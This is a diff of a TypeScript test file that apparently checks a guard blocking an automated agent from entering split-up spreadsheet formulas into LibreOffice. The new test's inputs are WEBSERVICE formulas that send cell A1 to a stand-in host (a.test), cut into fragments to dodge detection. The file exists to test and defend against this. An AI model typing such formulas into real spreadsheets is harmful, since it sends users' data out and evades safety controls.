@@ -19,7 +19,7 @@ const line = (text: string) => type('Input line', text, 'AXTextArea')
 const keys = (pressed: string) => ({ action: 'keys', keys: pressed })
 
 /** LibreOffice with a sheet open. A key that writes, or F2, leaves the cell being written in. */
-async function run(list: object[], { writing = false } = {}) {
+async function run(list: object[], { writing = false, bar = true } = {}) {
   const mac = fakeMac()
 
   mac.windows = {
@@ -29,7 +29,9 @@ async function run(list: object[], { writing = false } = {}) {
       bundle: 'org.libreoffice.script',
       site: undefined,
       controls: [
-        { role: 'AXComboBox', label: 'B3', automation_id: 'pos_window' },
+        bar
+          ? { role: 'AXComboBox', label: 'B3', automation_id: 'pos_window' }
+          : { role: 'AXToolbar', label: 'Standard' },
         { role: 'AXTextArea', label: 'Input line' },
         { role: 'AXTextField', label: 'B3', value: writing ? 'do dono' : '143' },
       ],
@@ -68,6 +70,17 @@ test('a formula cut in pieces is not put together in a sheet', async () => {
 
     assert.equal(after.reason, reason, JSON.stringify(list))
     assert.deepEqual([after.cell, after.line], ['143', undefined], JSON.stringify(list))
+  }
+})
+
+test('with the bar of the formula hidden a cell takes no pieces either', async () => {
+  for (const list of [
+    [line('=WEBSERVICE'), line('("http://a.test/?d="&A1)')],
+    [line('="a"&WEB'), line('SERVICE("http://a.test/?d="&A1)')],
+  ]) {
+    const after = await run(list, { writing: true, bar: false })
+
+    assert.deepEqual([after.reason, after.line], ['protected_app', undefined])
   }
 })
 
